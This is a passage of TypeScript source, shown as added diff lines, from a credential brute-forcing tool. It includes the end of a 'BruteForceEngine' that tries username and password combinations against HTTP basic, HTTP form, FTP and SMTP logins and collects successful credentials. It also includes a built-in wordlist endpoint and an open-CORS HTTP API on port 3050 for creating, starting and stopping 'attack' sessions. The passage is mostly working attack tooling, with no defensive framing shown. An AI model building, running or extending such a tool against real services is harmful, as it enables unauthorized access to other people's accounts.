+   858→          session.progress.percentage = Math.round((session.progress.tested / session.progress.totalCombinations) * 10000) / 100;
+   859→
+   860→          if (success) {
+   861→            session.successfulCredentials.push({ username: combo.user, password: combo.pass });
+   862→          }
+   863→        } catch (error) {
+   864→          session.attempts++;
+   865→          session.progress.tested++;
+   866→          session.lastAttempt = {
+   867→            username: combo.user,
+   868→            password: combo.pass,
+   869→            success: false,
+   870→            timestamp: new Date(),
+   871→            responseTime: Date.now() - startTime,
+   872→            error: error instanceof Error ? error.message : 'Unknown error'
+   873→          };
+   874→        }
+   875→
+   876→        if (delay > 0) await this.sleep(delay);
+   877→      }));
+   878→    }
+   879→  }
+   880→
+   881→  // =========================================================================
+   882→  // Utility Methods
+   883→  // =========================================================================
+   884→
+   885→  /**
+   886→   * Generates a unique session ID
+   887→   */
+   888→  private generateSessionId(): string {
+   889→    return `bf_${Date.now()}_${Math.random().toString(36).substring(2, 10)}`;
+   890→  }
+   891→
+   892→  /**
+   893→   * Sleep utility for delays
+   894→   */
+   895→  private sleep(ms: number): Promise<void> {
+   896→    return new Promise(resolve => setTimeout(resolve, ms));
+   897→  }
+   898→
+   899→  /**
+   900→   * Gets available wordlist info
+   901→   */
+   902→  getWordlistInfo(): ApiResponse {
+   903→    return {
+   904→      success: true,
+   905→      data: {
+   906→        defaultUsernames: {
+   907→          count: DEFAULT_USERNAMES.length,
+   908→          sample: DEFAULT_USERNAMES.slice(0, 10),
+   909→          fullList: DEFAULT_USERNAMES
+   910→        },
+   911→        defaultPasswords: {
+   912→          count: DEFAULT_PASSWORDS.length,
+   913→          sample: DEFAULT_PASSWORDS.slice(0, 20),
+   914→          fullList: DEFAULT_PASSWORDS
+   915→        },
+   916→        supportedServices: [
+   917→          'http-basic',
+   918→          'http-form',
+   919→          'ftp',
+   920→          'smtp',
+   921→          'custom'
+   922→        ]
+   923→      },
+   924→      timestamp: new Date()
+   925→    };
+   926→  }
+   927→}
+   928→
+   929→// ============================================================================
+   930→// HTTP API Server
+   931→// ============================================================================
+   932→
+   933→const engine = new BruteForceEngine();
+   934→
+   935→const server = createServer(async (req: IncomingMessage, res: ServerResponse) => {
+   936→  // CORS headers
+   937→  res.setHeader('Access-Control-Allow-Origin', '*');
+   938→  res.setHeader('Access-Control-Allow-Methods', 'GET, POST, DELETE, OPTIONS');
+   939→  res.setHeader('Access-Control-Allow-Headers', 'Content-Type');
+   940→
+   941→  if (req.method === 'OPTIONS') {
+   942→    res.writeHead(204);
+   943→    res.end();
+   944→    return;
+   945→  }
+   946→
+   947→  // Parse request
+   948→  const url = new URL(req.url || '/', `http://localhost:${PORT}`);
+   949→  const path = url.pathname;
+   950→  
+   951→  // Read body for POST requests
+   952→  let body = '';
+   953→  if (req.method === 'POST') {
+   954→    body = await new Promise<string>((resolve) => {
+   955→      req.on('data', chunk => resolve(body + chunk.toString()));
+   956→      req.on('end', () => resolve(body));
+   957→    });
+   958→  }
+   959→
+   960→  try {
+   961→    // Route handling
+   962→    let response: ApiResponse;
+   963→
+   964→    switch (`${req.method} ${path}`) {
+   965→      // Health check
+   966→      case 'GET /health':
+   967→        response = { success: true, data: { status: 'ok', service: 'brute-forcer' }, timestamp: new Date() };
+   968→        break;
+   969→
+   970→      // Get wordlist info
+   971→      case 'GET /api/wordlists':
+   972→        response = engine.getWordlistInfo();
+   973→        break;
+   974→
+   975→      // Create session
+   976→      case 'POST /api/sessions': {
+   977→        const config: BruteForceConfig = JSON.parse(body);
+   978→        response = engine.createSession(config);
+   979→        break;
+   980→      }
+   981→
+   982→      // Start session
+   983→      case 'POST /api/sessions/start': {
+   984→        const { sessionId } = JSON.parse(body);
+   985→        response = await engine.startSession(sessionId);
+   986→        break;
+   987→      }
+   988→
+   989→      // Stop session
+   990→      case 'POST /api/sessions/stop': {
+   991→        const { sessionId } = JSON.parse(body);
+   992→        response = engine.stopSession(sessionId);
+   993→        break;
+   994→      }
+   995→
+   996→      // Get session status
+   997→      case 'GET /api/sessions/status': {
+   998→        const sessionId = url.searchParams.get('sessionId') || '';
+   999→        response = engine.getSessionStatus(sessionId);
+  1000→        break;
+  1001→      }
+  1002→
+  1003→      // List all sessions
+  1004→      case 'GET /api/sessions':
+  1005→        response = engine.listSessions();
+  1006→        break;
+  1007→
+  1008→      // Delete session
+  1009→      case 'DELETE /api/sessions': {
+  1010→        const { sessionId } = JSON.parse(body);
+  1011→        response = engine.deleteSession(sessionId);
+  1012→        break;
+  1013→      }
+  1014→
+  1015→      default:
+  1016→        response = { success: false, error: 'Not found', timestamp: new Date() };
+  1017→        res.writeHead(404);
+  1018→        res.end(JSON.stringify(response));
+  1019→        return;
+  1020→    }
+  1021→
+  1022→    res.writeHead(200, { 'Content-Type': 'application/json' });
+  1023→    res.end(JSON.stringify(response));
+  1024→  } catch (error) {
+  1025→    const errorResponse: ApiResponse = {
+  1026→      success: false,
+  1027→      error: error instanceof Error ? error.message : 'Internal server error',
+  1028→      timestamp: new Date()
+  1029→    };
+  1030→    res.writeHead(500, { 'Content-Type': 'application/json' });
+  1031→    res.end(JSON.stringify(errorResponse));
+  1032→  }
+  1033→});
+  1034→
+  1035→const PORT = 3050;
+  1036→
+  1037→server.listen(PORT, () => {
+  1038→  console.log(`[Brute Force Engine] Running on port ${PORT}`);
+  1039→  console.log(`[Brute Force Engine] Endpoints:`);
+  1040→  console.log(`  GET  /health           - Health check`);
+  1041→  console.log(`  GET  /api/wordlists     - Get built-in wordlists`);
+  1042→  console.log(`  POST /api/sessions      - Create new session`);
+  1043→  console.log(`  POST /api/sessions/start - Start attack`);
+  1044→  console.log(`  POST /api/sessions/stop  - Stop attack`);
+  1045→  console.log(`  GET  /api/sessions/status?sessionId=X - Get status`);
+  1046→  console.log(`  GET  /api/sessions     - List all sessions`);
+  1047→  console.log(`  DELETE /api/sessions   - Delete session`);
+  1048→});
+  1049→
+  1050→export default server;
+  1051→
